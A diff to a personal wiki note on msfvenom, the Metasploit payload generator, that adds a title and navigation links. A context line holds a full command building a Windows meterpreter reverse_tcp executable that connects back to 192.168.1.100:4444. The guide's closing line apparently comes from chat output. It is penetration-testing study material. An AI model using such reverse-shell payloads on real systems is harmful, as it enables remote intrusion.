@@ -1,3 +1,6 @@
+# MsVenom
+> 🏛️ [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
+
 Below is an ultra-comprehensive guide for **msfvenom**—the payload generator and encoder tool of the Metasploit Framework. This guide covers everything from installation and basic syntax to advanced payload customization, encoding techniques, and integration into exploitation workflows.
 
 ---
@@ -172,3 +175,7 @@ msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.100 LPORT=4444 -f ex
 ---
 
 This comprehensive guide covers everything you need to know about msfvenom—from basic payload generation to advanced encoding, customization, and integration into your exploitation workflows. Let me know if you need further details or additional sections!l
+
+---
+> [!INFO] 🗂️ Navigation
+> 🏛️ Home → [[🏛️ HOME]]  ·  [[🗂️ UTILS_HUB]]
